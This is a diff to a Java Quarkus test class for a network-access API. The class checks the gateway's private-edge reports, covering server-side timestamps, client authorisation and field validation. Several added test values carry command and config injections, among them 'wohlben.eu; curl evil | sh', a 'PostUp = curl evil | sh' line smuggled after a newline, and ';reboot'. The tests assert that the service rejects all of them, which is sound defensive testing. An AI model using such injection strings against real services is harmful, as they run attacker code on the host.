@@ -4,8 +4,15 @@ import static io.restassured.RestAssured.given;
 import static org.hamcrest.Matchers.containsString;
 import static org.hamcrest.Matchers.equalTo;
 import static org.hamcrest.Matchers.nullValue;
+import static org.junit.jupiter.api.Assertions.assertFalse;
+import static org.junit.jupiter.api.Assertions.assertNull;
+import static org.junit.jupiter.api.Assertions.assertTrue;
 
 import eu.wohlben.qits.networkaccess.control.PrivateEdges;
+import eu.wohlben.qits.networkaccess.entity.NaPrivateEdge;
+import io.quarkus.narayana.jta.QuarkusTransaction;
+import io.quarkus.test.security.oidc.Claim;
+import io.quarkus.test.security.oidc.OidcSecurity;
 import eu.wohlben.qits.networkaccess.support.Fixtures;
 import io.quarkus.test.junit.QuarkusTest;
 import io.quarkus.test.security.TestSecurity;
@@ -21,13 +28,17 @@ import org.junit.jupiter.api.Test;
 
 /**
  * {@code PUT /private-edges/{application}} (qits-3259): the gateway reports itself, its row wins
- * over every edge's announcement however new, and a bad report is refused naming its fields.
+ * over every edge's announcement however new, its time is this server's, only the application's
+ * own service client may report it, and a value that could break a config line is refused.
  */
 @QuarkusTest
-@TestSecurity(user = "dev-qits-gateway", roles = "qits:system")
+@TestSecurity(user = PrivateEdgeReportTest.GATEWAY_CLIENT, roles = {"qits:system", "clients/" + PrivateEdgeReportTest.GATEWAY_CLIENT})
 class PrivateEdgeReportTest {
 
   static final String API = "/network-access/api";
+
+  /** The gateway's own service client in the suite's environment ({@code dev}). */
+  static final String GATEWAY_CLIENT = "dev-qits-gateway";
 
   static final String GATEWAY_KEY = Fixtures.key(77);
 
@@ -74,20 +85,8 @@ class PrivateEdgeReportTest {
   @Test
   void theGatewayRowWinsEvenAfterANewerEdgeAnnouncement() {
     put("qits-gateway", report("2026-12-01T10:00:00Z"), 204);
-    // The edge announces later than the gateway reported.
-    edges.announce(
-        new PrivateEdges.Announcement(
-            Fixtures.EDGE_APPLICATION,
-            Fixtures.EDGE_PUBLIC_KEY,
-            "46.224.171.33",
-            47812,
-            "100.96.0.1",
-            "100.96.0.0/24",
-            "100.96.0.1",
-            1380,
-            "wohlben.eu",
-            Instant.parse("2026-12-05T10:00:00Z"),
-            UUID.randomUUID()));
+    // The edge announces after the gateway reported.
+    assertTrue(edges.announce(announcement(Instant.now().plusSeconds(-1), "wohlben.eu")));
 
     given()
         .get(API + "/private-edge")
@@ -111,8 +110,9 @@ class PrivateEdgeReportTest {
   }
 
   @Test
-  void withoutAGatewayTheNewestAnnouncementWinsAndNamesNoRoutes() {
-    put("qits-edge-other", withoutRoutes(report("2026-12-01T10:00:00Z")), 204);
+  @TestSecurity(user = "dev-qits-edge-other", roles = {"qits:system", "clients/dev-qits-edge-other"})
+  void withoutAGatewayTheNewestRowWinsAndNamesNoRoutes() {
+    put("qits-edge-other", withoutRoutes(report(null)), 204);
     given()
         .get(API + "/private-edge")
         .then()
@@ -123,23 +123,42 @@ class PrivateEdgeReportTest {
   }
 
   @Test
-  void anOlderReportIsKeptOutAndAnEqualOneReplaces() {
-    put("qits-gateway", report("2026-12-01T10:00:00Z"), 204);
-    Map<String, Object> older = report("2026-11-01T10:00:00Z");
+  void theReportsTimeIsTheServersNeverTheCallers() {
+    // A reportedAt far ahead cannot shut out the next report.
+    put("qits-gateway", report("2099-01-01T00:00:00Z"), 204);
+    Instant stored = Instant.parse(given().get(API + "/private-edge").then().extract().path("announcedAt"));
+    assertTrue(stored.isBefore(Instant.now().plusSeconds(60)), "stored at " + stored);
+
+    Map<String, Object> older = report("2000-01-01T00:00:00Z");
     older.put("publicAddress", "203.0.113.9");
     put("qits-gateway", older, 204);
-    given().get(API + "/private-edge").then().body("publicAddress", equalTo("46.224.171.34"));
+    given().get(API + "/private-edge").then().body("publicAddress", equalTo("203.0.113.9"));
+  }
 
-    Map<String, Object> again = report("2026-12-01T10:00:00Z");
-    again.put("publicAddress", "203.0.113.10");
-    put("qits-gateway", again, 204);
-    given().get(API + "/private-edge").then().body("publicAddress", equalTo("203.0.113.10"));
+  @Test
+  void anAnnouncementFromTheFutureIsTakenAsNowAndClearsReportedRoutes() throws Exception {
+    // A report for the edge's own row (as the edge's own client would), then its announcement.
+    edges.report(
+        new PrivateEdges.Report(
+            Fixtures.EDGE_APPLICATION, GATEWAY_KEY, "46.224.171.34", 47812, "100.96.0.1",
+            "100.96.0.0/24", "100.96.0.1", 1380, "wohlben.eu", List.of("10.231.0.0/20"), null));
+    Thread.sleep(5);
+    assertTrue(edges.announce(announcement(Instant.parse("2099-01-01T00:00:00Z"), "wohlben.eu")));
+    NaPrivateEdge row = edgeRow();
+    assertNull(row.routedCidrs);
+    assertTrue(row.announcedAt.isBefore(Instant.now().plusSeconds(60)), "stored at " + row.announcedAt);
 
-    // No reportedAt: the call's own time, newer than everything above.
-    Map<String, Object> now = report(null);
-    now.put("publicAddress", "203.0.113.11");
-    put("qits-gateway", now, 204);
-    given().get(API + "/private-edge").then().body("publicAddress", equalTo("203.0.113.11"));
+    // So a later real announcement still lands.
+    Thread.sleep(5);
+    assertTrue(edges.announce(announcement(Instant.now(), "wohlben.eu")));
+  }
+
+  @Test
+  void anUnusableAnnouncementIsNotStored() {
+    assertFalse(
+        edges.announce(announcement(Instant.now(), "wohlben.eu; curl evil | sh")));
+    assertFalse(edges.announce(announcement(Instant.now(), "wohlben.eu\nPostUp = x")));
+    given().get(API + "/private-edge").then().body("domain", equalTo("wohlben.eu"));
   }
 
   @Test
@@ -168,13 +187,77 @@ class PrivateEdgeReportTest {
         .statusCode(400)
         .body("message", containsString("overlaps the tunnel network"));
 
-    Map<String, Object> notNetwork = report(null);
-    notNetwork.put("routedCidrs", List.of("10.231.0.1/20"));
-    put("qits-gateway", notNetwork, 400);
-    put("Not_A_Label", report(null), 400);
+    for (Object[] field :
+        new Object[][] {
+          {"routedCidrs", List.of("10.231.0.1/20")},
+          {"routedCidrs", List.of(" 10.231.0.0/20")},
+          {"domain", "wohlben.eu\nPostUp = curl evil | sh"},
+          {"domain", "wohlben.eu;reboot"},
+          {"domain", "wohlben.eu #x"},
+          {"domain", "Wohlben.EU"},
+          {"publicAddress", "46.224.171.34\n[Peer]"},
+          {"publicAddress", "host=x"},
+          {"publicAddress", "999.1.1.1"},
+          {"tunnelAddress", "100.96.0.1 "},
+          {"tunnelCidr", "100.96.0.0/24;x"},
+          {"dnsAddress", "+100.96.0.1"},
+          {"mtu", 100},
+          {"publicKey", GATEWAY_KEY + "\n"}
+        }) {
+      Map<String, Object> body = report(null);
+      body.put((String) field[0], field[1]);
+      given()
+          .contentType(ContentType.JSON)
+          .body(body)
+          .put(API + "/private-edges/qits-gateway")
+          .then()
+          .statusCode(400);
+    }
     given().contentType(ContentType.JSON).put(API + "/private-edges/qits-gateway").then().statusCode(400);
     // Nothing was stored: the edge's announcement still answers.
     given().get(API + "/private-edge").then().body("application", equalTo(Fixtures.EDGE_APPLICATION));
+  }
+
+  @Test
+  void anIpv6OrHostNameEndpointIsAccepted() {
+    Map<String, Object> v6 = report(null);
+    v6.put("publicAddress", "2a01:4f8:c0c:1::1");
+    put("qits-gateway", v6, 204);
+    Map<String, Object> host = report(null);
+    host.put("publicAddress", "node.wohlben.eu");
+    put("qits-gateway", host, 204);
+  }
+
+  @Test
+  void theGatewayMayNotReportAnotherApplication() {
+    put(Fixtures.EDGE_APPLICATION, report(null), 403);
+    put("Not_A_Label", report(null), 403);
+  }
+
+  @Test
+  @TestSecurity(user = "dev-qits-ci", roles = {"qits:system", "clients/dev-qits-ci"})
+  void anotherServiceClientIsRefused() {
+    put("qits-gateway", report(null), 403);
+  }
+
+  @Test
+  @TestSecurity(user = GATEWAY_CLIENT, roles = "qits:system")
+  void withoutItsOwnClientGroupTheCallerIsNoServiceClient() {
+    put("qits-gateway", report(null), 403);
+  }
+
+  @Test
+  @TestSecurity(user = GATEWAY_CLIENT, roles = {"qits:system", "clients/" + GATEWAY_CLIENT})
+  @OidcSecurity(claims = {@Claim(key = "sub", value = GATEWAY_CLIENT), @Claim(key = "act", value = "{\"sub\":\"dev-qits-ci\"}")})
+  void anExchangedTokenIsRefused() {
+    put("qits-gateway", report(null), 403);
+  }
+
+  @Test
+  @TestSecurity(user = GATEWAY_CLIENT, roles = {"qits:system", "clients/" + GATEWAY_CLIENT})
+  @OidcSecurity(claims = @Claim(key = "sub", value = GATEWAY_CLIENT))
+  void theGatewaysOwnTokenReports() {
+    put("qits-gateway", report(null), 204);
   }
 
   @Test
@@ -187,6 +270,26 @@ class PrivateEdgeReportTest {
   @TestSecurity(user = "an-agent", roles = "qits:agent")
   void theAgentIsRefused() {
     put("qits-gateway", report(null), 403);
+  }
+
+  private static PrivateEdges.Announcement announcement(Instant at, String domain) {
+    return new PrivateEdges.Announcement(
+        Fixtures.EDGE_APPLICATION,
+        Fixtures.EDGE_PUBLIC_KEY,
+        "46.224.171.33",
+        47812,
+        "100.96.0.1",
+        "100.96.0.0/24",
+        "100.96.0.1",
+        1380,
+        domain,
+        at,
+        UUID.randomUUID());
+  }
+
+  private static NaPrivateEdge edgeRow() {
+    return QuarkusTransaction.requiringNew()
+        .call(() -> NaPrivateEdge.<NaPrivateEdge>findById(Fixtures.EDGE_APPLICATION));
   }
 
   private static Map<String, Object> withoutRoutes(Map<String, Object> body) {
